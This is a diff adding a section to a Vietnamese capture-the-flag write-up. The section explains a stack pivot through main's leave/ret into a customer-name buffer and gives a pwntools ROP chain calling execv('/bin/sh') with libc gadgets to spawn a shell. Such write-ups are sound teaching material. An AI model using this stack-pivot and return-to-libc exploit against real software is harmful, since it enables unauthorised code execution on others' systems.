@@ -670,3 +670,26 @@ libc.address = libc_leak - 0x87cc0
 
 - Giờ đã có được libc, giai đoạn tiếp theo em cần là Return về system để tạo shell
 - Nhưng em đã dùng hết 1 lần read của place_order(), không còn hàm nào còn buffer overflow để em ghi đè saved-rip nữa
+
+- Giờ em cần xem vị trí hiện tại em đang đứng. Em đang ở hàm main() và RBP = customer_name = 0x405060, em cần return vào chuỗi ROP của em. Nếu em thực hiện `leave` và `ret` thêm lần nữa, sau khi `mov rsp, rbp` và `pop rbp` thì ở lệnh `ret` rip sẽ nhảy vào giá trị RBP+8, tức là cusstomer_name+8.
+- Vậy em chỉ cần để customer_name là 8 byte rác và customer_name+8 là chuỗi ROP mà em cần nhảy vào là em con thể tạo được shell.
+
+<img width="1582" height="781" alt="Screenshot 2026-12-26 185103" src="https://github.com/user-attachments/assets/c9bd3aa7-d3f9-49c5-9739-537c9fdf858d" />
+
+- Giờ em chỉ cần nhập chuỗi ROP của em vào customer_name+8 lúc nhập tên khách hàng, sau đó chọn thoát thì ở hàm main sẽ thực hiện leave và return vào chuỗi ROP của em
+
+### RETURN TO SHELL
+```py
+### RET TO SHELL
+pop_rdi = 0x000000000010f84b + libc.address
+pop_rsi = 0x0000000000110b3d + libc.address
+
+
+payload = b'A'*8        #byte rac    
+payload += p64(pop_rdi) + p64(next(libc.search(b'/bin/sh\0')))      #rip
+payload += p64(pop_rsi) + p64(0)     
+payload += p64(libc.sym['execv'])                   
+p.sendlineafter(b'lua chon> ', b'1')
+p.sendlineafter(b'Ten khach hang> ', payload)
+p.sendlineafter(b'lua chon> ', b'5')
+```
